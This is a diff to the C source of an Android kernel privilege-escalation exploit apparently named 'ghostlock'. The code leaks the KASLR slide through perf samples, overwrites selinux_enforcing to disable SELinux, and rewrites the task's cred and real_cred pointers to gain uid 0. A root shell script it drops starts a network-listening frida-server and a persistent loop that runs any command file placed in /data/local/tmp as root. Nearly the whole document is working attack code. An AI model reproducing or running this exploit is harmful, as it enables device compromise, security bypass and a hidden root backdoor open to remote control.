@@ -375,10 +375,11 @@ static int wait_for_ksu_status(void) {
 }
 
 static void slab_drain(void) {
-  struct timespec up;
-  clock_gettime(CLOCK_BOOTTIME, &up);
-  int waves = (up.tv_sec > 60) ? 5 : 2;
-  int batch = (up.tv_sec > 60) ? 400 : 200;
+  /* Drop the previous attempt's 512MB flood mapping first: forking while it
+   * is mapped copies its page tables into every drain child. */
+  release_flood_pages();
+  int waves = 2;
+  int batch = 200;
   for (int wave = 0; wave < waves; wave++) {
     pid_t *drain = calloc(batch, sizeof(pid_t));
     int n = 0;
@@ -403,95 +404,138 @@ static void write_root_script(void) {
   unlink("/data/local/tmp/.ghostlock_ksu.status");
   const char *script =
     "#!/system/bin/sh\n"
-    "ROOT_LOG=/data/local/tmp/.ghostlock_root.log\n"
+    "LOG=/data/local/tmp/.ghostlock_root.log\n"
     "STATUS=/data/local/tmp/.ghostlock_ksu.status\n"
-    "diag() { echo \"$*\"; echo \"$*\" >>$ROOT_LOG; }\n"
+    "diag() { echo \"$*\"; echo \"$*\" >>$LOG; }\n"
     "report_status() { printf '%s\\n' \"$1\" >$STATUS; }\n"
     "report_status pending\n"
     "diag '[+] root shell pid='$$' uid='$(id -u)\n"
     "if [ -x /data/local/tmp/.ghostlock_fixpol.sh ]; then\n"
-    "  diag '[*] repairing SELinux policy before KernelSU'\n"
-    "  if /system/bin/sh /data/local/tmp/.ghostlock_fixpol.sh; then\n"
-    "    diag '[+] early SELinux policy repair succeeded'\n"
-    "    diag '[*] keeping SELinux permissive until KernelSU is ready'\n"
-    "  else\n"
-    "    diag '[!] early SELinux policy repair failed; see .ghostlock_policy.log'\n"
-    "  fi\n"
-    "  rm -f /data/local/tmp/.ghostlock_fixpol.sh\n"
-    "else\n"
-    "  diag '[!] policy repair script was not created'\n"
+    "  diag '[*] repairing SELinux policy'\n"
+    "  /system/bin/sh /data/local/tmp/.ghostlock_fixpol.sh\n"
+    "  diag '[*] policy repair rc='$?\n"
     "fi\n"
-    "KSUD=$(find /data/app -path '*/com.resukisu.resukisu*/lib/arm64/libksud.so' 2>/dev/null | head -1)\n"
-    "if [ -z \"$KSUD\" ]; then KSUD=/data/adb/ksu/bin/ksud; fi\n"
-    "KSU_READY=0\n"
-    "if grep -q kernelsu /proc/modules 2>/dev/null; then\n"
-    "  diag '[+] KernelSU already loaded'\n"
-    "  KSU_READY=1\n"
-    "elif [ -x \"$KSUD\" ] || [ -f \"$KSUD\" ]; then\n"
-    "  diag '[*] ksud:' $KSUD\n"
-    "  chmod 755 \"$KSUD\" 2>/dev/null\n"
-    "  KVER=$(uname -r | cut -d. -f1-2)\n"
-    "  AVER=$(uname -r | grep -o 'android[0-9]*')\n"
-    "  KMI=\"${AVER}-${KVER}\"\n"
-    "  diag '[*] KMI=' $KMI\n"
-    "  mkdir -p /data/adb/ksu 2>/dev/null\n"
-    "  diag '[*] ksud late-load --kmi' $KMI\n"
-    "  KSUD_LOG=/data/local/tmp/.ghostlock_ksud.log\n"
-    "  rm -f \"$KSUD_LOG\"\n"
-    "  setsid \"$KSUD\" late-load --kmi \"$KMI\" </dev/null >\"$KSUD_LOG\" 2>&1 &\n"
-    "  KSUD_PID=$!\n"
-    "  diag '[*] ksud pid='$KSUD_PID\n"
-    "  KSUD_EXITED=0\n"
-    "  for w in $(seq 1 30); do\n"
-    "    if ! kill -0 \"$KSUD_PID\" 2>/dev/null; then KSUD_EXITED=1; break; fi\n"
-    "    sleep 1\n"
-    "  done\n"
-    "  if [ \"$KSUD_EXITED\" = 1 ]; then\n"
-    "    wait \"$KSUD_PID\"; KSUD_STATUS=$?\n"
-    "    diag '[*] ksud exit='$KSUD_STATUS\n"
-    "  else\n"
-    "    diag '[!] ksud still running after 30s; capturing process state'\n"
-    "    cat /proc/$KSUD_PID/status >>$ROOT_LOG 2>&1\n"
-    "    cat /proc/$KSUD_PID/wchan >>$ROOT_LOG 2>&1\n"
-    "  fi\n"
-    "  if [ -s \"$KSUD_LOG\" ]; then\n"
-    "    diag '[*] ksud output:'\n"
-    "    tail -n 40 \"$KSUD_LOG\"\n"
-    "    tail -n 40 \"$KSUD_LOG\" >>$ROOT_LOG\n"
-    "  fi\n"
+    "if [ -x /data/local/tmp/frida-server ]; then\n"
+    "  diag '[*] starting frida-server'\n"
+    "  setsid /system/bin/sh -c 'while true; do /data/local/tmp/frida-server -l 0.0.0.0:27042 </dev/null >>/data/local/tmp/frida.log 2>&1; echo \"frida-server exited rc=$?\" >>/data/local/tmp/frida.log; sleep 1; done' </dev/null >/dev/null 2>&1 &\n"
+    "  FS_PID=$!\n"
+    "  echo $FS_PID >/data/local/tmp/frida.pid\n"
+    "  sleep 2\n"
+    "  diag '[*] frida-server launcher pid='$FS_PID\n"
     "fi\n"
-    "if grep -q kernelsu /proc/modules 2>/dev/null; then KSU_READY=1; fi\n"
-    "if [ \"$KSU_READY\" = 1 ]; then\n"
-    "  diag '[+] KSU LOADED'\n"
-    "  grep kernelsu /proc/modules\n"
-    "  RSPROP=$(find /data/app -path '*/com.resukisu.resukisu*/lib/arm64/libksud.so' 2>/dev/null | head -1)\n"
-    "  if [ -n \"$RSPROP\" ]; then\n"
-    "    chmod 755 \"$RSPROP\" 2>/dev/null\n"
-    "    ADB_PORT=$(cat /data/local/tmp/a/adb_port 2>/dev/null || echo 5555)\n"
-    "    \"$RSPROP\" resetprop -p persist.adb.tcp.port $ADB_PORT 2>&1 && echo \"[+] persist.adb.tcp.port=$ADB_PORT set via resetprop\"\n"
-    "    \"$RSPROP\" resetprop service.adb.tcp.port $ADB_PORT 2>/dev/null\n"
+    "report_status ready\n"
+    "diag '[+] helpers started; keeping root alive'\n"
+    "while true; do\n"
+    "  if [ -f /data/local/tmp/.ghostlock_cmd ]; then\n"
+    "    mv /data/local/tmp/.ghostlock_cmd /data/local/tmp/.ghostlock_cmd.run\n"
+    "    /system/bin/sh /data/local/tmp/.ghostlock_cmd.run >/data/local/tmp/.ghostlock_cmd.out 2>&1\n"
+    "    echo \"cmd done rc=$?\" >>/data/local/tmp/.ghostlock_cmd.out\n"
     "  fi\n"
-    "  rm -f /data/local/tmp/.ghostlock_w1\n"
-    "  APK=$(pm path com.resukisu.resukisu 2>/dev/null | sed 's/package://')\n"
-    "  if [ -n \"$APK\" ] && [ -x /data/adb/ksud ]; then\n"
-    "    /data/adb/ksud kernel dynamic-manager set-apk \"$APK\" 2>/dev/null && echo '[+] dynamic manager set'\n"
-    "  fi\n"
-    "  echo 1 > /sys/fs/selinux/enforce 2>/dev/null\n"
-    "  diag '[*]' $(id) 'enforce='$(cat /sys/fs/selinux/enforce 2>/dev/null)\n"
-    "  report_status ready\n"
-    "  diag '[+] done'\n"
-    "else\n"
-    "  echo 1 > /sys/fs/selinux/enforce 2>/dev/null\n"
-    "  diag '[*]' $(id) 'enforce='$(cat /sys/fs/selinux/enforce 2>/dev/null)\n"
-    "  report_status failed:module-not-loaded\n"
-    "  diag '[!] KSU NOT loaded'\n"
-    "fi\n"
-    "if [ -t 0 ]; then exec /system/bin/sh -i; fi\n";
+    "  sleep 3\n"
+    "done\n";
   if (!policy_script_ready) {
     pr_info("root script: early policy repair script unavailable\n");
   }
   write(sfd, script, strlen(script));
   close(sfd);
+}
+
+/* leak_kernel_slide - derive the arm64 KASLR virtual offset from perf
+ * kernel-IP samples (perf_event_paranoid = -1 on yunluo).
+ *
+ * Every sample IP equals (static kernel address + slide); the slide is
+ * 2 MB aligned and, per arch/arm64/kernel/kaslr.c, lies in
+ * [BIT(VA_BITS_MIN-3), BIT(VA_BITS_MIN-3) + mask] = [64 GB, 192 GB)
+ * (measured 0x1BB3600000 on this device). For each sample we check
+ * whether it lands inside one of the syscall-path functions below; the
+ * implied slide collects a vote. */
+static uint32_t perf_slide_votes[0x18000];
+
+static uintptr_t leak_kernel_slide(void) {
+  static const struct { uint64_t base; uint32_t len; } funcs[] = {
+    {0xffffffc008164758ULL, 0xb8},   /* __arm64_sys_getpid */
+    {0xffffffc008162d74ULL, 0xb4},   /* __arm64_sys_gettid */
+    {0xffffffc008164658ULL, 0x100},  /* __arm64_sys_getppid */
+    {0xffffffc008162d4cULL, 0x28},   /* __arm64_sys_getuid */
+    {0xffffffc008164c18ULL, 0x28},   /* __arm64_sys_geteuid */
+    {0xffffffc008164bf0ULL, 0x28},   /* __arm64_sys_getgid */
+    {0xffffffc008164c40ULL, 0x28},   /* __arm64_sys_getegid */
+    {0xffffffc0081919c4ULL, 0x28},   /* __arm64_sys_sched_yield */
+    {0xffffffc00809502cULL, 0x270},  /* el0_svc_common */
+    {0xffffffc008094f94ULL, 0x98},   /* do_el0_svc */
+    {0xffffffc00973b5ccULL, 0x98},   /* el0_svc */
+    {0xffffffc008013300ULL, 0x10},   /* ret_to_user */
+    {0xffffffc008012700ULL, 0x1c0},  /* el0_sync */
+    {0xffffffc008012e00ULL, 0x1b0},  /* el0_irq */
+    {0xffffffc00973b4dcULL, 0x48},   /* el0_sync_handler */
+  };
+  struct perf_event_attr pe;
+  memset(&pe, 0, sizeof(pe));
+  pe.type = PERF_TYPE_SOFTWARE;
+  pe.size = sizeof(pe);
+  pe.config = PERF_COUNT_SW_CPU_CLOCK;
+  pe.sample_period = 4000;
+  pe.sample_type = PERF_SAMPLE_IP;
+  pe.disabled = 1;
+  pe.exclude_user = 1;
+  pe.exclude_hv = 1;
+  pe.exclude_idle = 1;
+  errno = 0;
+  int fd = (int)syscall(__NR_perf_event_open, &pe, 0, -1, -1, 0);
+  if (fd < 0) {
+    pr_error("slide perf_event_open failed errno=%d\n", errno);
+    return 0;
+  }
+  size_t msz = 4096 * 33;
+  void *buf = mmap(NULL, msz, PROT_READ | PROT_WRITE, MAP_SHARED, fd, 0);
+  if (buf == MAP_FAILED) {
+    pr_error("slide perf mmap failed errno=%d\n", errno);
+    close(fd);
+    return 0;
+  }
+  memset(perf_slide_votes, 0, sizeof(perf_slide_votes));
+  ioctl(fd, PERF_EVENT_IOC_ENABLE, 0);
+  for (volatile int i = 0; i < 300000; i++) syscall(__NR_getpid);
+  ioctl(fd, PERF_EVENT_IOC_DISABLE, 0);
+  struct perf_event_mmap_page *hdr = buf;
+  uint64_t head = hdr->data_head;
+  __sync_synchronize();
+  char *base = (char *)buf + 4096;
+  size_t dsz = 4096 * 32;
+  uint64_t pos = hdr->data_tail;
+  int samples = 0;
+  while (pos < head) {
+    struct perf_event_header *ev = (void *)(base + (pos % dsz));
+    if (ev->size == 0) break;
+    if (ev->type == PERF_RECORD_SAMPLE) {
+      uint64_t ip = *(uint64_t *)((char *)ev + sizeof(*ev));
+      samples++;
+      for (size_t i = 0; i < sizeof(funcs) / sizeof(funcs[0]); i++) {
+        uint64_t d = (ip - funcs[i].base) & 0x1fffffULL;
+        if (d < funcs[i].len) {
+          uint64_t sl = ip - (funcs[i].base + d);
+          if (sl < 0x3000000000ULL)
+            perf_slide_votes[sl >> 21]++;
+        }
+      }
+    }
+    pos += ev->size;
+  }
+  hdr->data_tail = head;
+  munmap(buf, msz);
+  close(fd);
+  uint32_t best = 0, bi = 0;
+  for (uint32_t i = 0; i < 0x18000; i++) {
+    if (perf_slide_votes[i] > best) { best = perf_slide_votes[i]; bi = i; }
+  }
+  if (best < 2) {
+    pr_error("slide leak failed samples=%d best_votes=%u\n", samples, best);
+    return 0;
+  }
+  uintptr_t slide = (uintptr_t)bi << 21;
+  pr_info("KASLR slide=%016zx votes=%u samples=%d\n",
+          (size_t)slide, best, samples);
+  return slide;
 }
 
 /* perf_find_task - only used when perf is available (shell context) */
@@ -565,7 +609,22 @@ static void child_main(struct child_pipes *p) {
   if (!my_task) _exit(1);
   char cmd;
   while (read(p->cmd_r, &cmd, 1) == 1) {
-    if (cmd == 'C') { uint32_t uid = getuid(); write(p->uid_w, &uid, sizeof(uid)); }
+    if (cmd == 'C') {
+      /* W2 points this task's cred at the init_cred image address. rb_erase's
+       * `child->__rb_parent_color = pc` side effect overwrites the first 8
+       * bytes of init_cred (usage + uid): uid becomes high32(target-8) =
+       * 0xffffff81, while gid/euid/suid/fsuid stay 0 and all caps stay full.
+       * We still have CAP_SETUID + euid 0, so rewrite real/effective/saved
+       * uid to 0 (prepare_creds/commit_creds allocates a clean cred) before
+       * reporting. Only do this once the cred no longer is the original one. */
+      if (getuid() != geteuid() || getuid() != 0) {
+        if (geteuid() == 0) {
+          setresuid(0, 0, 0);
+        }
+      }
+      uint32_t uid = getuid();
+      write(p->uid_w, &uid, sizeof(uid));
+    }
     else if (cmd == 'G') break;
   }
   close(p->cmd_r); close(p->uid_w);
@@ -614,10 +673,14 @@ int run_exploit(int argc, char **argv) {
   init_ashmem_path();
   pin_to_core(CORE);
 
-  kaslr_slide = 0;
-  kaslr_base = KIMAGE_TEXT_BASE;
-  if (active_offsets->kimage_text_base) {
-    kaslr_base = active_offsets->kimage_text_base;
+  {
+    uintptr_t slide = leak_kernel_slide();
+    if (!slide) {
+      pr_error("KASLR slide leak failed; refusing to guess text addresses\n");
+      return 1;
+    }
+    kaslr_slide = slide;
+    kaslr_base = KIMAGE_TEXT_BASE + slide;
   }
   kaslr_done = 1;
 
@@ -635,27 +698,53 @@ int run_exploit(int argc, char **argv) {
   if (!selinux_ok && umh_available) {
     /* UMH path: mode=4 redirects miscdevice fops via W0's pi_tree.
      * miscdevice starts at ASHMEM_FOPS_PTR (repr(transparent) Registration).
-     * fops at miscdevice+0x10 = ASHMEM_MISC_FOPS. */
-    pr_info("UMH path: fops redirect (mode=4)...\n");
-    slab_drain();
-    TIMER("pre-UMH drain");
-    do_one_write(data_addr(ASHMEM_MISC_FOPS), "fops redirect", 4);
-    TIMER("fops redirect done");
-    selinux_ok = check_selinux_off();
+     * fops at miscdevice+0x10 = ASHMEM_MISC_FOPS.
+     * The pselect route is probabilistic; retry until the route signalled. */
+    for (int umh_try = 1; umh_try <= 8 && !root_child_done; umh_try++) {
+      pr_info("UMH path: fops redirect (mode=4) try=%d/8...\n", umh_try);
+      slab_drain();
+      TIMER("pre-UMH drain");
+      pselect_last_route_signal = 0;
+      do_one_write(data_addr(ASHMEM_MISC_FOPS), "fops redirect", 4);
+      TIMER("fops redirect done");
+      selinux_ok = check_selinux_off();
+      if (root_child_done) break;
+      if (pselect_last_route_signal) break;
+      pr_warning("UMH fops redirect route missed; retrying\n");
+    }
   }
 
   if (!selinux_ok && !root_child_done) {
-    /* Fallback: direct PI write to selinux_enforcing */
+    /* Fallback: direct PI write to selinux_enforcing.
+     * Target is the KIMAGE alias (text_addr) using the perf-leaked KASLR
+     * virtual slide; it does not depend on memstart_addr (randomized by
+     * linear-region KASLR) or on the physical kernel load address.
+     * KIMAGE .data is writable. */
     slab_drain();
     TIMER("pre-W1 drain");
-    for (int att = 1; att <= 5 && !selinux_ok; att++) {
-      pr_info("Write 1 attempt %d/5\n", att);
-      do_one_write(data_addr(SELINUX_ENFORCING), "W1: SELinux", 1);
+    for (int att = 1; att <= 6 && !selinux_ok; att++) {
+      uintptr_t target = text_addr(SELINUX_ENFORCING);
+      pr_info("Write 1 attempt %d/6 target=%016zx\n", att, target);
+      do_one_write(target, "W1: SELinux", 1);
+      {
+        extern void dump_ghostlock_payload(const char *tag);
+        if (getenv("PAYDUMP")) dump_ghostlock_payload("W1");
+      }
       usleep(100000);
       if (check_selinux_off()) { pr_success("SELinux DISABLED\n"); selinux_ok = 1; }
     }
     if (!selinux_ok) { pr_error("Write 1 failed\n"); return 1; }
     TIMER("Write 1 complete");
+    /* honor-brpnx1 fix: restart this process so W2 runs with a fresh state
+     * (W1's pselect route left dup2'd pipe FDs behind; the re-exec'd process
+     * sees SELinux already off and goes straight to W2). */
+    pr_success("W1 done — restarting for W2 with clean state...\n");
+    {
+      char *const self_argv[] = { "/proc/self/exe", NULL };
+      execv(self_argv[0], self_argv);
+    }
+    pr_error("execv /proc/self/exe failed errno=%d\n", errno);
+    return 1;
   } else if (!selinux_ok && root_child_done) {
     selinux_ok = 1;
   } else {
@@ -672,6 +761,10 @@ int run_exploit(int argc, char **argv) {
 
   /* Phase 2 fallback: Find child task_struct + cred overwrite */
   pr_info("UMH not available, falling back to W2 cred path\n");
+  /* W1's pselect route dup2'd pipe read-ends into FDs 0..319 and left high
+   * FDs behind; close them all so W2 gets a clean FD table for its pipe. */
+  pr_info("Cleaning up FDs from W1...\n");
+  for (int fd = 3; fd < PSELECT_ROUTE_NFDS + 128; fd++) close(fd);
   slab_drain();
   TIMER("pre-W2 drain");
 
@@ -706,6 +799,18 @@ int run_exploit(int argc, char **argv) {
   int got_root = 0;
   for (int round = 1; round <= 10 && !got_root; round++) {
     pr_info("round %d/10: cred write\n", round);
+    slab_drain();
+    /* Both task->real_cred (0x778) and task->cred (0x780) must point to the
+     * same cred. commit_creds() (reached from setresuid/setuid/exec) does
+     * BUG_ON(task->cred != task->real_cred->...), i.e. BUG_ON(task->cred !=
+     * old) with old = task->real_cred, which panics the kernel if only cred
+     * was rewritten (observed: device reboot right after W2 hit + setresuid).
+     * The ghost write primitive writes one 8-byte slot per chainwalk, so do
+     * real_cred first, then cred. */
+    if (!do_one_write(child_task + TASK_REAL_CRED_OFF, "W2: real_cred", 2)) {
+      pr_warning("W2: real_cred preparation failed on round %d\n", round);
+      continue;
+    }
     slab_drain();
     if (!do_one_write(child_task + TASK_CRED_OFF, "W2: cred", 2)) {
       pr_warning("W2: cred preparation failed on round %d\n", round);
@@ -820,10 +925,14 @@ static int run_write1_only(void) {
   init_p0_profile();
   init_ashmem_path();
   pin_to_core(CORE);
-  kaslr_slide = 0;
-  kaslr_base = KIMAGE_TEXT_BASE;
-  if (active_offsets->kimage_text_base) {
-    kaslr_base = active_offsets->kimage_text_base;
+  {
+    uintptr_t slide = leak_kernel_slide();
+    if (!slide) {
+      pr_error("KASLR slide leak failed; refusing to guess text addresses\n");
+      return 1;
+    }
+    kaslr_slide = slide;
+    kaslr_base = KIMAGE_TEXT_BASE + slide;
   }
   kaslr_done = 1;
 
